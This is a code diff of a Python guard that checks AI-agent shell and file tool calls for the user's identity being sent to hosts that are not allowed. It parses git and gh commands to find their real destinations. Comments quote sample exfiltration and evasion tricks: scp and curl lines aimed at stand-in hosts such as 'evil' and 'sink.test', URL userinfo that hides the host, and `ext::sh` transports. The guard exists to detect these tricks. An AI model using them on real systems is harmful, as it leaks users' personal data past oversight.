@@ -8,7 +8,10 @@ import base64
 import binascii
 import html
 import ipaddress
+import os
 import re
+import shlex
+import subprocess  # nosec B404
 import unicodedata
 from dataclasses import dataclass, field, replace
 from pathlib import Path
@@ -113,7 +116,10 @@ def _split_chain(text: str) -> list[str]:
 
 _CHAIN_TOK = re.compile(r"""\\.|'[^']*'?|"(?:\\.|[^"\\])*"?|&&|\|\||;|\n""", re.S)
 # (`echo X > f && python send.py` reads f at run time, so a write next to a network command is kept)
-_LOCAL_ONLY = re.compile(r"\s*(?:git\s+(?:config|commit|tag|log|show|status|add|init)\b|cd\s|export\s+GIT_)")
+# `git -c user.name="First Last" commit ...` is as local as `git commit` (0.2.5: once hosts were judged per segment,
+# it turned the question on the user's own upstream push line into a block)
+_LOCAL_ONLY = re.compile(r"""\s*(?:git\s+(?:-c\s+(?:[^\s"']|"[^"]*"|'[^']*')+\s+)*"""
+                         r"(?:config|commit|tag|log|show|status|add|init)\b|cd\s|export\s+GIT_)")
 _EXT = r"\.(?:py|js|mjs|cjs|ts|sh|bash|ps1|rb|pl|php)"
 _SCRIPT = re.compile(r'"([^"]+' + _EXT + r')"|\'([^\']+' + _EXT + r')\'|([^\s"\';|&]+' + _EXT + r')(?=[\s"\';|&]|$)')
 _CD = re.compile(r'\bcd\s+(?:"([^"]+)"|([^\s;&|]+))')
@@ -248,13 +254,22 @@ _GH_FLAGS = {"--web", "-w", "--draft", "-d", "--comments", "-c", "--fill", "--fi
              "--source", "--help", "-h"}
 
 
+# 0.2.5: the repository named by position is the user's own account too: `gh repo view OWNER/REPO` (it blocked a
+# status check of the project's own repo, 2026-12-08), `gh repo list OWNER`, and the owner in a `gh api` endpoint
+# (`gh api repos/OWNER/REPO/...`). Only the first positional word after read-only subcommands: `gh repo create -d
+# OWNER/x name` read the description as the repository and cut it (Sol review r1 of 0.2.5); create / edit / rename
+# post text, so they are checked whole.
+_GH_REPO_SUBS = {"view", "clone", "list"}
+_API_OWNER = re.compile(r"""['"]?/?(?:repos|users)/([\w-]+)(?=/|['"]?$)""")
+
+
 def forge_cut(text: str) -> str:
     if not re.search(r"\bgh\b", text, re.I):
         return text
-    spans, end, cmd, gh, want, val = [], 0, True, False, False, False
+    spans, end, cmd, gh, want, val, words =[], 0, True, False, False, False, []
     for m in _TOK.finditer(text):
         if re.search(r"[;&|\n()]", text[end:m.start()]):
-            cmd, gh, want, val = True, False, False, False
+            cmd, gh, want, val, words = True, False, False, False, []
         end, tok, start = m.end(), m.group(0), None
         if cmd:
             if re.fullmatch(r"\w+=\S*", tok):
@@ -275,8 +290,26 @@ def forge_cut(text: str) -> str:
                 start = m.start() + 7
             elif tok.startswith("-R"):
                 start = m.start() + 2
-            if start is not None and (o := _REPO_OWNER.match(text, start, m.end())):
+            elif not tok.startswith("-"):
+                words.append(tok.strip("'\""))
+                if words[0] == "repo" and len(words) == 3 and words[1] in _GH_REPO_SUBS:
+                    if words[1] == "list" and re.fullmatch(r"['\"]?[\w-]+['\"]?", tok):
+                        o = re.search(r"[\w-]+", tok)
+                        spans.append((m.start() + o.start(), m.start() + o.end()))
+                    else:
+                        start = m.start()
+                elif words[0] == "api" and len(words) == 2 and (o := _API_OWNER.match(text, m.start(), m.end())):
+                    spans.append(o.span(1))
+            if (start is not None and gh_repo_target(text[start:m.end()]) in ("", "github.com")
+                    and (o := _REPO_OWNER.match(text, start, m.end()))):
+                # only a repository argument that gh itself reads as OWNER/REPO (its default host) or as a github.com
+                # one; an argument that names another host, or that cannot be read the way gh reads it, keeps its
+                # owner: nobody knows where it goes (Sol review r4)
                 spans.append(o.span(1))
+    if spans and (any(h != "github.com" for h in implied_hosts(text)) or gh_hosts_unsure()):
+        # the owner is the user's own github.com account; on another forge (GitHub Enterprise, GH_HOST, a positional
+        # HOST/OWNER/REPO) the same word may be the user's name sent to a host nobody approved (Sol review r2)
+        return text
     for a, b in reversed(spans):
         text = text[:a] + "owner" + text[b:]
     return text
@@ -524,9 +557,332 @@ _PROTO_REL = re.compile(r"(?<![\w:/])//([A-Za-z0-9-]+(?:\.[A-Za-z0-9-]+)*\.[A-Za
 FUZZY_MAX = 256_000
 
 
+# Issue #2 (2026-11-11): an SSH remote (`ssh://git@host:2222/first.last/repo.git`, `git@host:first.last/repo`) on
+# an allowed host gets the same question as an https remote. Only for a shell line that is one plain git command
+# (no pipe, substitution, chaining, redirection or escape) whose every remote address is read here; options that run
+# a program or change the transport (`-c core.sshCommand=`, `--upload-pack`, `ext::`) keep the block.
+# Each subcommand is read by its own grammar (Sol review r1 of 0.2.5): which options exist, which take a value, and
+# which positional word is the remote. An option not listed, a named remote instead of an address, `--all`, or a
+# transport option leaves the command unread, and an unread git remote command keeps the block.
+_GIT_GRAMMAR = {
+    # sub: (flag options, options that take a value, index of the remote among positionals, max positionals)
+    "clone": ({"-q", "--quiet", "-v", "--verbose", "--progress", "--bare", "--mirror", "--single-branch",
+               "--no-single-branch", "--no-tags", "--recursive", "--recurse-submodules", "--shallow-submodules",
+               "--no-shallow-submodules", "-n", "--no-checkout", "--sparse", "--remote-submodules"},
+              {"-b", "--branch", "--depth", "-o", "--origin", "--filter", "--shallow-since", "--shallow-exclude",
+               "-j", "--jobs"}, 0, 2),
+    "ls-remote": ({"-h", "--heads", "-t", "--tags", "--refs", "-q", "--quiet", "--exit-code", "--symref"},
+                  {"--sort"}, 0, 99),
+    "fetch": ({"-q", "--quiet", "-v", "--verbose", "--progress", "-p", "--prune", "-t", "--tags", "-n", "--no-tags",
+               "--unshallow", "-f", "--force", "--dry-run"}, {"--depth"}, 0, 99),
+    "pull": ({"-q", "--quiet", "-v", "--verbose", "--progress", "--ff-only", "--ff", "--no-ff", "-r", "--rebase",
+              "--no-rebase", "-t", "--tags", "--no-tags", "-f", "--force", "--unshallow"}, {"--depth"}, 0, 99),
+    "push": ({"-u", "--set-upstream", "-f", "--force", "--force-with-lease", "--tags", "--follow-tags", "-q",
+              "--quiet", "-v", "--verbose", "--progress", "-n", "--dry-run", "-d", "--delete", "--no-verify",
+              "--atomic"}, set(), 0, 99),
+    "remote add": ({"-f", "--tags", "--no-tags"}, {"-m", "--master", "-t", "--track", "--mirror"}, 1, 2),
+    "remote set-url": ({"--push", "--add", "--delete"}, set(), 1, 3),
+    "submodule add": ({"-f", "--force", "-q", "--quiet"}, {"-b", "--branch", "--name", "--depth"}, 0, 2),
+}
+_SSH_URL = re.compile(r"(?:git\+)?ssh://(?:[^@/\s\[\]]+@)?(\[[0-9a-f:.]+\]|[a-z0-9.-]+)(?::\d+)?(?:/\S*)?", re.I)
+_GIT_URL = re.compile(r"(?:https?|git)://([a-z0-9.-]+)(?::\d+)?(?:[/?#]\S*)?", re.I)
+# `[user@]host:path`, also with an absolute path (`git@host:/srv/repo.git`), not `host://` and not a drive `C:\`
+_SCP_LIKE = re.compile(r"(?:[^@/\s:\[\]]+@)?([a-z0-9][a-z0-9.-]*[a-z0-9]|\[[0-9a-f:.]+\]):(?!//)\S*", re.I)
+_REWRITES: dict[str, list[str] | None] = {}
+
+
+def _git_rewrites(cwd: str | None) -> list[str] | None:
+    """`url.<base>.insteadOf` / `pushInsteadOf` prefixes in the git config git will read: an address that starts
+    with one goes somewhere else than it says (Sol review r1). Read once per folder; None when the config could not
+    be read (no git, a broken config, a timeout: Sol review r2), and then the target is not known."""
+    key = cwd or ""
+    if key not in _REWRITES:
+        try:
+            r = subprocess.run(["git", "config", "--get-regexp", r"^url\..*\.(push)?insteadof$"],  # noqa: S607
+                               capture_output=True, text=True, timeout=3, cwd=cwd or None)  # nosec B603 B607
+            # exit 1: no such key
+            _REWRITES[key] = ([ln.split(None, 1)[1] for ln in r.stdout.splitlines() if len(ln.split(None, 1)) == 2]
+                              if r.returncode in (0, 1) else None)
+        except (OSError, subprocess.SubprocessError, ValueError):
+            _REWRITES[key] = None
+    return _REWRITES[key]
+
+
+def _address_host(t: str) -> str | None:
+    """The host of a git remote address, or None when the word is no address this can read."""
+    if re.match(r"[a-z][\w+.-]*::", t, re.I) or t.lower().startswith("file://"):
+        return None  # `ext::sh -c ...` and other remote helpers; a local file
+    m = (_SSH_URL.fullmatch(t) or _GIT_URL.fullmatch(t)) if "://" in t else _SCP_LIKE.fullmatch(t)
+    return m.group(1).strip("[]").lower().rstrip(".") if m else None
+
+
+def _git_sub(toks: list[str]) -> tuple[str, list[str]] | None:
+    """(subcommand, its arguments) of `git [-C dir] <sub> ...`, or None."""
+    if not toks or re.split(r"[/\\]", toks[0])[-1].lower().removesuffix(".exe") != "git":
+        return None
+    i = 1
+    rest = toks[i:]  # `git -C dir ...` stays unread: that repository's config may rewrite the address (Sol r2)
+    if len(rest) >= 2 and f"{rest[0]} {rest[1]}" in _GIT_GRAMMAR:
+        return f"{rest[0]} {rest[1]}", rest[2:]
+    if rest[:1] and rest[0] in _GIT_GRAMMAR:
+        return rest[0], rest[1:]
+    if i < len(toks) and toks[i].startswith("-"):
+        return "?", rest  # `git -c core.sshCommand=... clone`: a global option before the subcommand
+    return None
+
+
+def is_git_remote_command(cmd: str) -> bool:
+    """A shell segment that runs a git command which talks to a remote (read or not)."""
+    words = [m.group(0).strip("'\"") for m in _TOK.finditer(cmd)]
+    while words and re.fullmatch(r"\w+=\S*", words[0]):
+        words.pop(0)
+    if not words or re.split(r"[/\\]", words[0])[-1].lower().removesuffix(".exe") != "git":
+        return False
+    return any(w in ("clone", "fetch", "pull", "push", "ls-remote", "remote", "submodule") for w in words[1:])
+
+
+def git_remote_hosts(cmd: str, cwd: str | None = None) -> list[str] | None:
+    """Hosts of the remote addresses of a single plain git command, read by the subcommand's grammar; None when the
+    segment is anything else or cannot be read (then a git remote command keeps the block)."""
+    if not isinstance(cmd, str) or re.search(r"[;&|\n`$<>()\\]", cmd):
+        return None
+    try:
+        toks = shlex.split(cmd)
+    except ValueError:
+        return None
+    parsed = _git_sub(toks)
+    if not parsed or parsed[0] == "?":
+        return None
+    sub, args = parsed
+    flags, valued, at, most = _GIT_GRAMMAR[sub]
+    pos, it, ended = [], iter(args), False
+    for t in it:
+        if ended or not t.startswith("-") or t == "-":
+            pos.append(t)
+        elif t == "--":
+            ended = True
+        elif t in flags or (t.split("=", 1)[0] in flags and t.startswith("--force-with-lease")):
+            continue
+        elif t in valued:
+            if next(it, None) is None:
+                return None
+        elif "=" in t and t.split("=", 1)[0] in valued:
+            continue
+        else:
+            return None  # an option this does not know may take the next word or change the transport
+    if len(pos) <= at or len(pos) > most:
+        return None
+    addresses = [pos[at]] + ([pos[at + 1]] if sub == "remote set-url" and len(pos) > at + 1 else [])
+    hosts = [_address_host(a) for a in addresses]
+    if not all(hosts):
+        return None  # a named remote (`origin`), a local path or an unreadable address: the target is not known here
+    rewrites = _git_rewrites(cwd)
+    if rewrites is None or any(a.startswith(p) for a in addresses for p in rewrites):
+        return None
+    return hosts
+
+
+def implied_hosts(cmd: str, cwd: str | None = None) -> list[str]:
+    """Destinations a gh segment has without naming a URL: the value of --hostname, the HOST of
+    `-R/--repo HOST/OWNER/REPO` (also `-RHOST/...`, `--repo=HOST/...`), else GH_HOST, the HOST of GH_REPO, else the
+    hosts of the folder's git remotes when one is not github.com (gh picks its host from them), else github.com.
+    Other commands add nothing (their URLs speak for themselves)."""
+    out = []
+    for seg in _split_chain(cmd):
+        toks = [m.group(0).strip("'\"") for m in _TOK.finditer(seg)]
+        while toks and re.fullmatch(r"\w+=\S*", toks[0]):
+            toks.pop(0)
+        if not toks or re.split(r"[/\\]", toks[0])[-1].lower().removesuffix(".exe").removesuffix(".cmd") != "gh":
+            continue
+        hosts, repo_given = [], False
+        for a, b in zip(toks[1:], toks[2:] + [""], strict=True):
+            val = None
+            if a == "--hostname":
+                hosts.append(b)
+            elif a.startswith("--hostname="):
+                hosts.append(a.split("=", 1)[1])
+            elif a in ("-R", "--repo"):
+                val = b
+            elif a.startswith("--repo="):
+                val = a.split("=", 1)[1]
+            elif a.startswith("-R") and len(a) > 2:
+                val = a[2:].lstrip("=")
+            if val is not None:
+                repo_given = True
+                if target := gh_repo_target(val):  # `--repo https://github.com/OWNER/REPO`, `-R HOST/OWNER/REPO`
+                    hosts.append(target)
+            elif not a.startswith("-") and (_gh_is_url(a) or _GH_HOST_REPO.fullmatch(a)):
+                # `gh repo view ghe.example/acme/widget`, `gh repo view https://ghe.example/acme/widget` (Sol r2, r3),
+                # also `https://ghe/acme/widget`, `git@ghe.example:acme/widget.git`, `ssh://...` (Sol r4)
+                if target := gh_repo_target(a) or _url_host(a):
+                    hosts.append(target)
+        if not hosts:
+            env = os.environ.get("GH_HOST", "").strip()
+            repo = os.environ.get("GH_REPO", "").strip()
+            if env:
+                hosts.append(env)
+            elif repo.count("/") >= 2:
+                hosts.append(repo.split("/", 1)[0])
+            elif not repo_given and not repo:
+                hosts += [h for h in _remote_hosts(cwd) if h != "github.com"]
+            # gh's default is github.com only when gh is logged in there or nowhere: a gh logged in only to an
+            # Enterprise host talks to that host (Sol review r3)
+            logged = _gh_logged_in()
+            hosts = hosts or (logged if logged and "github.com" not in logged else ["github.com"])
+        out += list(dict.fromkeys(h.lower().rstrip(".") for h in hosts))
+    return out
+
+
+_GH_LOGINS: list[list[str]] = []
+
+
+def gh_config_dir() -> str:
+    """gh's configuration folder, in go-gh's order (pkg/config ConfigDir): GH_CONFIG_DIR, else XDG_CONFIG_HOME/gh,
+    else %AppData%/GitHub CLI on Windows, else ~/.config/gh. One folder: gh does not fall back to the next one
+    (Sol review r4: the guard read AppData before XDG_CONFIG_HOME)."""
+    if d := os.environ.get("GH_CONFIG_DIR", ""):
+        return d
+    if x := os.environ.get("XDG_CONFIG_HOME", ""):
+        return os.path.join(x, "gh")
+    if os.name == "nt" and (a := os.environ.get("APPDATA", "")):
+        return os.path.join(a, "GitHub CLI")
+    return os.path.join(os.path.expanduser("~"), ".config", "gh")
+
+
+# a top-level key of hosts.yml: `host:`, `"host":`, `host: # comment` (Sol review r5: an inline comment hid the only
+# Enterprise host, so the guard assumed github.com while gh talked to that host)
+_YAML_TOP_KEY = re.compile(r"""("[^"\n]*"|'[^'\n]*'|[^\s#:'"{}\[\]?&*!|>%@`-][^:#\n]*?)\s*:(?:\s+#.*)?\s*$""")
+_YAML_SKIP = re.compile(r"\s*(?:#.*)?$|(?:---|\.\.\.)\s*(?:#.*)?$|\s")  # blank, comment, document marker, nested
+
+
+def _gh_logged_in() -> list[str]:
+    """Hosts in hosts.yml of gh's configuration folder (gh_config_dir); [] when there is none. A top-level line this
+    reader cannot parse (flow style, anchors, complex keys) makes the result unsure: see gh_hosts_unsure."""
+    if not _GH_LOGINS:
+        found: list[str] = []
+        unsure = False
+        try:
+            text = Path(gh_config_dir(), "hosts.yml").read_text(encoding="utf-8")
+        except (OSError, ValueError):
+            text = ""
+        text = text.removeprefix("\ufeff")
+        content = [ln for ln in text.splitlines() if not re.match(r"\s*(?:#.*)?$", ln)]
+        # Only the shape gh itself writes is trusted: the root mapping at column 0, one document, no tabs. Anything
+        # else (an indented root, Sol review r6; a second document, directives, tab indentation) is unsure: the
+        # owner is kept, which costs at most a question, never a leak.
+        if content and content[0][:1].isspace():
+            unsure = True
+        if sum(1 for ln in content if re.match(r"(?:---|\.\.\.)(?:\s|$)", ln)) > (1 if content and
+                                                                               content[0].startswith("---") else 0):
+            unsure = True
+        if any("\t" in ln[:len(ln) - len(ln.lstrip())] or ln.startswith("%") for ln in content):
+            unsure = True
+        for line in text.splitlines():
+            if m := _YAML_TOP_KEY.match(line):
+                found.append(m.group(1).strip("'\""))
+            elif not _YAML_SKIP.match(line):
+                unsure = True
+        _GH_LOGINS.append(found)
+        _GH_LOGINS.append([""] if unsure else [])
+    return _GH_LOGINS[0]
+
+
+def gh_hosts_unsure() -> bool:
+    """hosts.yml has a top-level line the reader could not parse: gh's default host is then unknown, and the owner of
+    a repository argument is kept (Sol review r5)."""
+    _gh_logged_in()
+    return bool(_GH_LOGINS[1]) if len(_GH_LOGINS) > 1 else False
+
+
+_REMOTES: dict[str, list[str]] = {}
+_GH_HOST_REPO = re.compile(r"[a-z0-9-]+(?:\.[a-z0-9-]+)+(?::\d+)?/[\w.-]+/[\w.-]+", re.I)
+_GH_URL_START = ("git@", "ssh:", "git+ssh:", "git:", "http:", "git+https:", "https:")
+_GH_POSSIBLE = _GH_URL_START[1:] + ("ftp:", "ftps:", "file:")
+
+
+def _gh_is_url(word: str) -> bool:
+    """go-gh internal/git IsURL: what gh treats as a URL rather than [HOST/]OWNER/REPO (case-sensitive, as in Go)."""
+    return word.strip("'\"").startswith(_GH_URL_START)
+
+
+def _url_host(word: str) -> str:
+    """The host of a URL-like word, read the way go-gh's ParseURL reads it ('' when there is none)."""
+    w = word.strip("'\"")
+    if not w.startswith(_GH_POSSIBLE) and ":" in w and "\\" not in w:
+        w = "ssh://" + w.replace(":", "/", 1)  # scp-like `git@host:owner/repo`
+    try:
+        host = urlsplit(w).hostname or ""
+    except ValueError:
+        return ""
+    return host.lower().rstrip(".")
+
+
+def gh_repo_target(word: str) -> str | None:
+    """The host a gh repository argument names, as go-gh's repository.Parse reads it: '' for OWNER/REPO (gh's
+    default host decides), the host of a URL (exactly OWNER/REPO in its path, `www.` dropped) or of HOST/OWNER/REPO,
+    and None when gh could not read it as a repository: then the destination is unknown (Sol review r4)."""
+    w = word.strip("'\"")
+    if _gh_is_url(w):
+        host = _url_host(w)
+        w2 = w if not (w.startswith("git@") and "://" not in w) else "ssh://" + w.replace(":", "/", 1)
+        try:
+            path = urlsplit(w2).path
+        except ValueError:
+            return None
+        if path.startswith("//"):
+            path = path[1:]
+        if not host or len(path.strip("/").split("/", 2)) != 2:
+            return None
+        return host.removeprefix("www.")
+    parts = w.split("/", 3)
+    if any(not p for p in parts) or len(parts) not in (2, 3):
+        return None
+    if len(parts) == 2:
+        return ""
+    return re.sub(r":\d+$", "", parts[0].lower()).rstrip(".")
+
+
+def _remote_hosts(cwd: str | None) -> list[str]:
+    key = cwd or ""
+    if key not in _REMOTES:
+        try:
+            r = subprocess.run(["git", "remote", "-v"], capture_output=True, text=True, timeout=3,  # noqa: S607
+                               cwd=cwd or None)  # nosec B603 B607
+            _REMOTES[key] = sorted({h for ln in r.stdout.splitlines() if len(ln.split()) >= 2
+                                    and (h := _address_host(ln.split()[1]))})
+        except (OSError, subprocess.SubprocessError, ValueError):
+            _REMOTES[key] = []
+    return _REMOTES[key]
+
+
+def shell_dest_ok(seg: str, allow_hosts: list[str], cwd: str | None = None) -> bool:
+    """Does every destination of this one shell segment lie on an allowed host? A single plain git remote command is
+    read by its grammar (issue #2); an unread one is not allowed. Otherwise the URLs in the segment plus the hosts
+    gh talks to (a gh segment names no URL) must all be allowed."""
+    seg = seg.strip().lstrip("({ \t").rstrip(")} \t")  # `(git remote get-url x || git remote add x URL)`
+    remotes = git_remote_hosts(seg, cwd)
+    if remotes is not None:
+        return all(_allowed(h, allow_hosts) for h in remotes)
+    if is_git_remote_command(seg):
+        return False
+    return host_allowed(seg + "".join(f" https://{h}/" for h in implied_hosts(seg, cwd)), allow_hosts)
+
+
 def host_allowed(text: str, allow_hosts: list[str]) -> bool:
     if _NON_HTTP.search(text):
         return False  # `scp f user@evil:/tmp # https://github.com`: the real target is not the URL
+    hosts = _url_hosts(text)
+    return bool(hosts) and all(_allowed(h, allow_hosts) for h in hosts)
+
+
+def foreign_url(text: str, allow_hosts: list[str]) -> bool:
+    """Does the text name a URL whose host is not allowed (or one that cannot be read)?"""
+    hosts = _url_hosts(text)
+    return hosts is None or not all(_allowed(h, allow_hosts) for h in hosts)
+
+
+def _url_hosts(text: str) -> list[str] | None:
+    """Hosts of every URL in the text; None when one hides its host."""
     hosts = []
     # every destination counts: URLs in the raw and URL-decoded text (`?next=https%3A%2F%2Fsink.test`), and
     # protocol-relative `//sink.test/` (fetch('//sink.test/?u=...') next to an allowed url; Sol review r2, 2026-11-01)
@@ -540,16 +896,16 @@ def host_allowed(text: str, allow_hosts: list[str]) -> bool:
                 parts = urlsplit(url)
                 host = parts.hostname
             except ValueError:
-                return False
+                return None
             # `https://trusted.test:pw@sink.test/`: userinfo hides the real host (final review, 2026-10-31);
             # a backslash in the host part (`https://sink.test\.trusted.test`) is a path separator to browsers.
             # A backslash later in the URL (a `\n` in code after it) is not (false block, 2026-11-01).
             if not host or "@" in authority or "\\" in authority:
-                return False
+                return None
             hosts.append(host.rstrip("."))
         for host in _PROTO_REL.findall(t):
             hosts.append(host.lower().rstrip("."))
-    return bool(hosts) and all(any(h == a or h.endswith("." + a) for a in allow_hosts) for h in hosts)
+    return hosts
 
 
 def _runs_network_script(command: str, cwd: str | None) -> bool:
@@ -590,6 +946,16 @@ def safe_ignore(ident: Identity) -> list[str]:
     return keep
 
 
+def shell_command(tool_input) -> str:
+    """The command of a shell tool call (Claude Code `command`, Codex `cmd` as a string or an argv list)."""
+    if not isinstance(tool_input, dict):
+        return tool_input if isinstance(tool_input, str) else ""
+    c = tool_input.get("command", tool_input.get("cmd"))
+    if isinstance(c, list):
+        return shlex.join(str(x) for x in c)
+    return c if isinstance(c, str) else ""
+
+
 def scan_tool_call(tool_name: str, tool_input, ident: Identity, strict: bool = False,
                    cwd: str | None = None) -> list[Finding]:
     """Findings for one PreToolUse event (Claude Code and Codex send the same tool_name / tool_input shape)."""
@@ -621,8 +987,39 @@ def scan_tool_call(tool_name: str, tool_input, ident: Identity, strict: bool = F
                 return []
         elif not NETWORK_CODE.search(code) or _local_only(code):
             return []
+    if tool_name in SHELL_TOOLS and ident.allow_hosts:
+        # 0.2.5 (Sol review r1): the allowed host is judged per segment, for the findings of that segment only. A
+        # whole-line judgement let `gh issue list; curl -d <name> $(cat url)` borrow gh's github.com for the curl.
+        # A shell line can still name an allowed host and send elsewhere (pipes, substitutions), so an allowed
+        # destination turns a block into a question, never into a pass.
+        bare = replace(ident, allow_hosts=[])
+        # a segment that sends nothing itself (`sed -i 's/x/<name>/' body.json`) may feed one that does, so its
+        # destinations are those of every sending segment of the line
+        net = [t for t in texts if NETWORK.search(t) or _runs_network_script(t, cwd)]
+        line_ok = None
+        # and a URL to a host that is not allowed anywhere in the call keeps every block, as before 0.2.5: lines of
+        # a heredoc program (`python - <<EOF`) are no separate commands, data on one line can go to a URL on another
+        foreign = foreign_url(joined, ident.allow_hosts)
+
+        def dest_ok(t: str) -> bool:
+            nonlocal line_ok
+            if foreign:
+                return False
+            if t in net:
+                return shell_dest_ok(t, ident.allow_hosts, cwd)
+            if line_ok is None:
+                line_ok = bool(net) and all(shell_dest_ok(s, ident.allow_hosts, cwd) for s in net)
+            return line_ok
+        pairs = [(f, dest_ok(t)) for t in texts for f in _findings(tool_name, [t], bare)]
+        if any(f.kind not in ASK_KINDS for f, _ in pairs):
+            pairs = [(f, ok) for f, ok in pairs if f.kind not in ASK_KINDS]  # exact matches first, as below
+        merged: dict[tuple[str, str], tuple[Finding, bool]] = {}
+        for f, ok in pairs:
+            prev = merged.get((f.kind, f.needle))
+            merged[(f.kind, f.needle)] = (f, ok and (prev is None or prev[1]))
+        return [Finding(f.kind + "@host", f.needle, f.where) if ok else f for f, ok in merged.values()]
     host_ok = bool(ident.allow_hosts) and host_allowed(joined, ident.allow_hosts)
-    if host_ok and tool_name not in SHELL_TOOLS:
+    if host_ok:
         if tool_name in FILE_TOOLS:
             # code that names only allowed hosts and builds no other destination (the same proof as for localhost)
             if _only_to(joined + "\n" + _file_text(tool_input), lambda h: _allowed(h, ident.allow_hosts)):
@@ -631,12 +1028,11 @@ def scan_tool_call(tool_name: str, tool_input, ident: Identity, strict: bool = F
             return []
         # an allowed URL next to code that builds another one, or a second destination in another field
         # (`{"url": "https://allowed.org", "host": "sink.test", "body": ...}`): scan as if nothing were allowed
-        host_ok = False  # (Sol review r3)
-    if host_ok:
-        # a shell line can name an allowed host and still send elsewhere (pipes, substitutions, git host:path;
-        # release review 2026-10-30), so an allowed host in a shell command turns a block into a question
-        return [Finding(f.kind + "@host", f.needle, f.where)
-                for f in scan_tool_call(tool_name, tool_input, replace(ident, allow_hosts=[]), strict, cwd)]
+    return _findings(tool_name, texts, ident)
+
+
+def _findings(tool_name: str, texts: list[str], ident: Identity) -> list[Finding]:
+    """Exact matches in these texts; only when there are none, look-alike spellings and contact fields."""
     needles = ident.needles()
     ignore = safe_ignore(ident)
     cut = re.compile("|".join(re.escape(x) for x in ignore), re.IGNORECASE) if ignore else None
